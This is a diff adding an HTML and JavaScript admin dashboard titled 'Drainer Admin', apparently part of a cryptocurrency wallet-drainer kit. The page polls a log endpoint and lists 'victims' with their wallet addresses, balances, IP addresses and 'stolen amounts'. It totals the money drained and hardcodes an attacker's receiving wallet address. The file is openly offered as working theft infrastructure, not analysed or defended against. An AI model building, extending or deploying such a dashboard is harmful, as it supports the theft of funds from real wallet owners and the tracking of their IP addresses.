@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Admin Panel</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Courier New', monospace;
+            background: #0a0a0a;
+            color: #00ff41;
+            padding: 20px;
+        }
+        h1 { color: #ff4444; border-bottom: 1px solid #ff4444; padding-bottom: 10px; margin-bottom: 20px; }
+        .stats-bar {
+            background: #1a1a1a;
+            border: 1px solid #ffaa00;
+            border-radius: 8px;
+            padding: 15px;
+            margin-bottom: 20px;
+            display: flex;
+            justify-content: space-around;
+        }
+        .stat-item { text-align: center; }
+        .stat-value { font-size: 28px; font-weight: bold; color: #ffaa00; }
+        .stat-label { color: #aaa; font-size: 12px; }
+        .victim-card {
+            background: #1a1a1a;
+            border: 1px solid #00ff41;
+            border-radius: 8px;
+            padding: 15px;
+            margin-bottom: 15px;
+        }
+        .victim-header {
+            display: flex;
+            justify-content: space-between;
+            color: #ffaa00;
+            margin-bottom: 10px;
+        }
+        .action-details {
+            color: #ddd;
+            font-size: 14px;
+            margin-left: 20px;
+        }
+        .drain-highlight {
+            background: #2a1a1a;
+            border-left: 4px solid #ff4444;
+            padding: 8px;
+            margin: 8px 0;
+            color: #ff6666;
+        }
+        .empty-message {
+            color: #666;
+            text-align: center;
+            padding: 50px;
+            font-size: 18px;
+        }
+        .refresh-btn {
+            background: #333;
+            color: #0f0;
+            border: 1px solid #0f0;
+            padding: 10px 20px;
+            cursor: pointer;
+            margin-bottom: 20px;
+            font-size: 16px;
+        }
+        .refresh-btn:hover { background: #444; }
+        .auto-refresh { color: #888; margin-left: 15px; }
+    </style>
+</head>
+<body>
+    <h1>Drainer Admin</h1>
+    <button class="refresh-btn" onclick="loadLogs()">🔄 Refresh</button>
+    <span class="auto-refresh">(Auto-refresh: 5s)</span>
+    
+    <div class="stats-bar" id="statsBar">
+        <div class="stat-item">
+            <div class="stat-value" id="totalVictims">0</div>
+            <div class="stat-label">Victims</div>
+        </div>
+        <div class="stat-item">
+            <div class="stat-value" id="totalDrained">$0</div>
+            <div class="stat-label">Total Drained</div>
+        </div>
+        <div class="stat-item">
+            <div class="stat-value" id="hackerWalletDisplay">-</div>
+            <div class="stat-label">Receiver</div>
+        </div>
+    </div>
+    
+    <div id="logsContainer"></div>
+
+    <script>
+        const HACKER_WALLET = "UQCLyoQqM3SqVR3YtFrdqDezWLMYbi_faFB790u_gh7p7H3Z";
+        
+        async function loadLogs() {
+            try {
+                const response = await fetch('/logs');
+                const data = await response.json();
+                const container = document.getElementById('logsContainer');
+                
+                document.getElementById('totalVictims').textContent = data.length;
+                const drainedVictims = data.filter(r => r.action === 'drainer_activated');
+                let totalLoss = 0;
+                drainedVictims.forEach(v => {
+                    if (v.data.stolenAmount) totalLoss += v.data.stolenAmount;
+                });
+                document.getElementById('totalDrained').textContent = '$' + totalLoss.toLocaleString(undefined, { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+                document.getElementById('hackerWalletDisplay').textContent = HACKER_WALLET.substring(0, 8) + '...';
+                
+                if (!data || data.length === 0) {
+                    container.innerHTML = '<div class="empty-message">No victims yet</div>';
+                    return;
+                }
+                
+                let html = '';
+                data.reverse().forEach(record => {
+                    const timestamp = new Date(record.timestamp).toLocaleString();
+                    let actionColor = '#00ff41';
+                    if (record.action === 'wallet_connected') actionColor = '#ffaa00';
+                    if (record.action === 'drainer_activated') actionColor = '#ff4444';
+                    
+                    html += `
+                        <div class="victim-card">
+                            <div class="victim-header">
+                                <span><strong style="color: ${actionColor};">[${record.action}]</strong></span>
+                                <span>${timestamp}</span>
+                            </div>
+                            <div style="margin: 5px 0; color: #aaa;">
+                                Session: ${record.id} | IP: ${record.ip || 'N/A'}
+                            </div>
+                            <div class="action-details">
+                                ${formatPayload(record.data, record.action)}
+                            </div>
+                        </div>
+                    `;
+                });
+                container.innerHTML = html;
+            } catch (err) {
+                document.getElementById('logsContainer').innerHTML = 
+                    '<div class="empty-message" style="color: #ff4444;">Error</div>';
+            }
+        }
+        
+        function formatPayload(data, action) {
+            if (!data || Object.keys(data).length === 0) return 'No additional data';
+            
+            let html = '';
+            if (data.walletType) html += `<span style="color: #0ff;">Wallet Type:</span> ${data.walletType}<br>`;
+            if (data.victimWallet) html += `<span style="color: #ffaa00;">Victim Wallet:</span> ${data.victimWallet}<br>`;
+            if (data.victimBalance) html += `<span style="color: #ffaa00;">Balance:</span> $${data.victimBalance.toLocaleString()}<br>`;
+            if (data.hackerWallet) html += `<span style="color: #ff6666;">Hacker Wallet:</span> ${data.hackerWallet}<br>`;
+            if (data.stolenAmount !== undefined) html += `<span style="color: #ff4444;">Stolen Amount:</span> $${data.stolenAmount.toLocaleString()}<br>`;
+            
+            if (action === 'drainer_activated') {
+                html += `<div class="drain-highlight">Transfer Complete</div>`;
+            }
+            
+            return html || 'No additional data';
+        }
+        
+        loadLogs();
+        setInterval(loadLogs, 5000);
+    </script>
+</body>
+</html>
